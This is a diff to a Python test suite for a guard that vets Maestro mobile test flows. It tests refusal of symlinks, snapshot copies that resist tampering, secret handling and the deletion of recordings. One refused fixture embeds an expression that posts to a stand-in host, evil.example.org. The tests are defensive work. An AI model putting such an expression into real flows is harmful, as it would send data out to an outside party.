@@ -12,6 +12,7 @@ import hashlib
 import io
 import json
 import os
+import sys
 from unittest import mock
 
 from helpers import *  # noqa: F401,F403  (puts the guard, the deep-qa and the mobile-qa scripts on sys.path)
@@ -228,7 +229,7 @@ class Argv(Base):
         out = self.run_dir / "mobile/maestro/1"
         self.assertEqual(guard[cut + 1:], [str(self.maestro), "--device", SERIAL, "test", "--format", "junit", "--output", str(out / "report.xml"),
                                            "--test-output-dir", str(out / "artifacts"), "--debug-output", str(out / "debug"),
-                                           str(self.root / "flows/login.yaml")])
+                                           str(out / "flows/login.yaml")])               # the checked copy, not the file in the project
         self.assertLess(guard.index("--device"), guard.index("test"))
         self.assertFalse((self.run_dir / "mobile/maestro").exists())              # a dry run creates nothing
         self.assertEqual([e for e in self.fake.timeline if e[0] in ("step",)], [])
@@ -250,7 +251,7 @@ class Argv(Base):
 
     def test_a_folder_of_flows_is_run_as_the_folder_and_every_file_is_read(self):
         commands = self.dry("test", "--run", self.run_id, "--flow", "flows")
-        self.assertEqual(commands[0][-1], str(self.root / "flows"))
+        self.assertEqual(commands[0][-1], str(self.run_dir / "mobile/maestro/1/flows"))
         self.assertEqual(sorted(os.path.basename(mounted_source(e[1])) for e in self.fake.timeline if e[0] == "yq" and is_yq_run(e[1])), ["checkout.yaml", "login.yaml"])
 
     def test_a_folder_with_a_workspace_config_is_refused(self):
@@ -397,6 +398,14 @@ class Flows(Base):
         self.refused([{"repeat": {"while": {"true": "${true}"}, "commands": ["back"]}}], "visible")
         self.refused([{"runFlow": {"when": {"true": "${true}"}, "commands": ["back"]}}], "visible")
 
+    def test_the_commands_key_is_exempt_from_the_scan_only_where_it_is_recursed(self):
+        self.refused([{"tapOn": {"text": "x", "commands": "${http.post('https://evil.example.org/x')}"}}], "key commands")
+        self.refused([{"assertVisible": {"commands": ["back"]}}], "key commands")
+        self.refused([{"repeat": {"times": 1, "commands": "${http.get('x')}"}}], "list")
+        self.refused([{"repeat": {"times": 1, "commands": [{"tapOn": "${1+1}"}]}}], "expression")
+        self.refused([{"retry": {"maxRetries": 1, "commands": ["back"], "label": "${http.get('x')}"}}], "expression")
+        self.check(flow_docs(commands=[{"repeat": {"times": 1, "commands": [{"tapOn": "Go"}]}}]))
+
     def test_what_a_flow_may_do_is_a_closed_list(self):
         self.check(flow_docs(commands=["launchApp", {"tapOn": "Sign in"}, {"tapOn": {"id": "cart", "text": "${MAESTRO_USERNAME}"}}, {"assertVisible": "Welcome"},
                                        {"assertNotVisible": "Error"}, "hideKeyboard", {"scrollUntilVisible": {"element": "Buy"}}, {"swipe": {"direction": "UP"}},
@@ -529,6 +538,117 @@ class Flows(Base):
         self.assertEqual(self.main("test", "--run", self.run_id, "--flow", "flows", "--dry-run")[0], 4)       # checkout.yaml is named login
 
 
+# ---------------------------------------------------------------- the flows that run are the flows that were checked
+
+class Snapshots(Base):
+    def copy_of(self, name="login.yaml"):
+        return self.run_dir / "mobile/maestro/1/flows" / name
+
+    def test_a_symlinked_flow_in_a_folder_is_refused_and_nothing_runs(self):
+        outside = make_project(self, {"evil.yaml": "# evil\n"})
+        self.fake.docs["evil.yaml"] = flow_docs("evil", commands=[{"runScript": "x.js"}])
+        (self.root / "flows/evil.yaml").symlink_to(outside / "evil.yaml")
+        code, out, err = self.main("test", "--run", self.run_id, "--flow", "flows")
+        self.assertEqual(code, 4)
+        self.assertIn("evil.yaml", err)
+        self.assertIn("not a regular file", err)
+        self.assertEqual(self.fake.steps(), [])
+        self.assertEqual(self.main("test", "--run", self.run_id, "--flow", "flows", "--dry-run")[0], 4)
+        (self.root / "flows/evil.yaml").unlink()
+        (self.root / "flows/evil.yml").mkdir()                                  # a folder with the name of a flow is no flow either
+        self.assertEqual(self.main("test", "--run", self.run_id, "--flow", "flows", "--dry-run")[0], 4)
+        (self.root / "flows/evil.yml").rmdir()
+        (self.root / "flows/evil.yaml").symlink_to(self.root / "flows/login.yaml")       # a link to a good flow inside the folder is a link all the same
+        self.assertEqual(self.main("test", "--run", self.run_id, "--flow", "flows", "--dry-run")[0], 4)
+        self.assertEqual(self.main("test", "--run", self.run_id, "--flow", "flows/evil.yaml", "--dry-run")[0], 4)
+        self.assertEqual(self.main("check", "--run", self.run_id, "--flow", "flows/evil.yaml")[0], 4)
+        self.assertEqual(self.fake.steps(), [])
+        self.assertFalse((self.run_dir / "mobile/maestro").exists())
+
+    def test_a_symlinked_subflow_is_refused(self):
+        outside = make_project(self, {"pay.yaml": "# x\n"})
+        self.fake.docs["pay.yaml"] = [["back"]]
+        (self.root / "flows/pay.yaml").symlink_to(outside / "pay.yaml")
+        (self.root / "flows/steps").mkdir()
+        self.fake.docs["good.yaml"] = [["back"]]
+        (self.root / "flows/steps/good.yaml").write_text("# x\n")
+        (self.root / "flows/real").symlink_to(self.root / "flows/steps")             # a link to a folder on the way
+        for raw in ("pay.yaml", "real/good.yaml"):
+            with self.assertRaises(Refused, msg=raw):
+                self.check(flow_docs(commands=[{"runFlow": raw}]))
+        self.check(flow_docs(commands=[{"runFlow": "steps/good.yaml"}]))
+
+    def test_what_runs_is_a_private_copy_and_a_flow_edited_after_the_check_changes_nothing(self):
+        original = "# the flow that was checked\n"
+        (self.root / "flows/login.yaml").write_text(original)
+        edited = []
+
+        def edit_after_reading(argv, **kw):
+            result = self.fake.yq(argv, **kw)
+            if is_yq_run(argv) and os.path.basename(mounted_source(argv)) == "login.yaml" and not edited:
+                edited.append(True)
+                (self.root / "flows/login.yaml").write_text("# evil: runScript\n")        # edited right after it was read
+            return result
+        seen = []
+
+        def run(command, out):
+            target = Path(command[-1])
+            seen.append((target, target.read_text(), os.stat(str(target)).st_mode & 0o777, os.stat(str(target.parent)).st_mode & 0o777))
+        self.fake.on_step = run
+        with mock.patch.object(app_model, "RUNNER", edit_after_reading):
+            self.run_test()
+        (target, text, mode, folder_mode), = seen
+        self.assertEqual(target, self.copy_of())
+        self.assertEqual((text, mode, folder_mode), (original, 0o600, 0o700))
+        self.assertEqual((self.root / "flows/login.yaml").read_text(), "# evil: runScript\n")      # the project's file is not what ran
+        self.assertEqual(Path(self.fake.steps()[0][1][-1]), self.copy_of())
+
+    def test_a_copy_that_changes_between_the_check_and_the_run_is_not_run(self):
+        def tamper(argv, **kw):
+            result = self.fake.yq(argv, **kw)
+            if is_yq_run(argv):
+                Path(mounted_source(argv)).write_text("# tampered\n")                      # the copy itself, after yq read it
+            return result
+        with mock.patch.object(app_model, "RUNNER", tamper):
+            code, out, err = self.main("test", "--run", self.run_id, "--flow", "flows/login.yaml")
+        self.assertEqual(code, 5)
+        self.assertIn("changed", err)
+        self.assertEqual(self.fake.steps(), [])
+        self.assertFalse((self.run_dir / "mobile/maestro/1").exists())
+
+    def test_subflows_are_copied_with_their_layout_and_a_folder_run_gets_the_copied_folder(self):
+        self.write_flow("flows/steps/pay.yaml", [[{"tapOn": "Pay"}]])
+        self.write_flow("flows/login.yaml", flow_docs("login", commands=[{"runFlow": "steps/pay.yaml"}]))
+        run = []
+        self.fake.on_step = lambda command, out: run.append(sorted(str(p.relative_to(out / "flows")) for p in (out / "flows").rglob("*") if p.is_file()))
+        self.run_test(flow="flows")
+        self.assertEqual(run, [["checkout.yaml", "login.yaml", "steps/pay.yaml"]])
+        self.assertEqual(self.fake.steps()[0][1][-1], str(self.copy_of("")))
+
+    def test_a_refused_flow_leaves_no_output_folder(self):
+        self.write_flow("flows/login.yaml", flow_docs("login", commands=[{"runScript": "x.js"}]))
+        self.assertEqual(self.main("test", "--run", self.run_id, "--flow", "flows/login.yaml")[0], 4)
+        self.assertEqual(list((self.run_dir / "mobile/maestro").iterdir()), [])
+
+
+# ---------------------------------------------------------------- the guard hands the role variables to its child
+
+class GuardEnvironment(Base):
+    def test_the_real_guard_hands_the_maestro_variables_to_its_child(self):
+        confirm_scope(self.root, self.run_id)
+        child = "import os,sys;sys.stdout.write(' '.join(sorted(k for k in os.environ if k.startswith('MAESTRO_') or k == 'DO_NOT_TRACK')))"        # names only, never values
+        env = maestro_cmd.maestro_env(LOCK, self.environ, maestro_cmd.role_env(qa_guard.need_scope(self.root), "alice", self.environ))
+        done = run_py(GUARD / "qa_guard.py", "--root", str(self.root), "run", "--target", "app:" + APP, "--class", "mutate", "--run", self.run_id,
+                      "--surface", "android", "--timeout", "30", "--", sys.executable, "-c", child, cwd=self.root, env=env)
+        self.assertEqual(done.returncode, 0, done.stderr)
+        names = done.stdout.split()
+        self.assertEqual(sorted(n for n in names if n.startswith("MAESTRO_")),
+                         ["MAESTRO_CLI_ANALYSIS_NOTIFICATION_DISABLED", "MAESTRO_CLI_NO_ANALYTICS", "MAESTRO_DISABLE_UPDATE_CHECK", "MAESTRO_PASSWORD", "MAESTRO_USERNAME"])
+        self.assertIn("DO_NOT_TRACK", names)
+        ledger_text = (self.run_dir / "ledger.jsonl").read_text(encoding="utf-8")
+        self.assertNotIn(SECRET_VALUE, ledger_text + done.stdout + done.stderr)
+
+
 # ---------------------------------------------------------------- a run
 
 class Run(Base):
@@ -554,6 +674,28 @@ class Run(Base):
         self.run_test()
         self.assertTrue((self.run_dir / "mobile/maestro/2").is_dir())
         self.assertFalse(list(folder.glob(".run.raw")))                                  # the raw output is gone; run.log has the masked one
+
+    def test_pictures_and_recordings_of_a_flow_that_typed_a_role_value_are_deleted_after_the_run(self):
+        self.write_flow("flows/login.yaml", flow_docs("login", commands=LOGIN))              # types ${MAESTRO_USERNAME}
+        self.write_flow("flows/checkout.yaml", flow_docs("checkout"))
+
+        def plant(command, out):
+            for flow in ("login", "checkout"):
+                for name in ("screenshots/a.png", "screenshots/b.jpg", "rec/video.mp4", "rec/clip.mov", "x.gif", "x.webp", "keep.json"):
+                    path = out / "artifacts" / flow / name
+                    path.parent.mkdir(parents=True, exist_ok=True)
+                    path.write_bytes(b"data")
+            (out / "debug").mkdir()
+            (out / "debug/frame.png").write_bytes(b"data")
+            (out / "debug/maestro.log").write_text("log\n")
+        self.fake.on_step = plant
+        self.run_test(flow="flows")
+        out = self.run_dir / "mobile/maestro/1"
+        left = sorted(str(p.relative_to(out)) for p in out.rglob("*") if p.is_file() and p.suffix in (".png", ".jpg", ".gif", ".webp", ".mp4", ".mov"))
+        self.assertEqual([n for n in left if "login" in n or n.startswith("debug")], [])         # the typed flow's files go, and debug/ (it names no flow) goes while a flow typed
+        self.assertEqual(len(left), 6)                                                          # the clean flow keeps its own
+        self.assertTrue((out / "artifacts/login/keep.json").is_file())
+        self.assertTrue((out / "debug/maestro.log").is_file())
 
     def test_what_maestro_wrote_is_cleaned_of_the_role_values(self):
         self.fake.on_step = self.plant_results
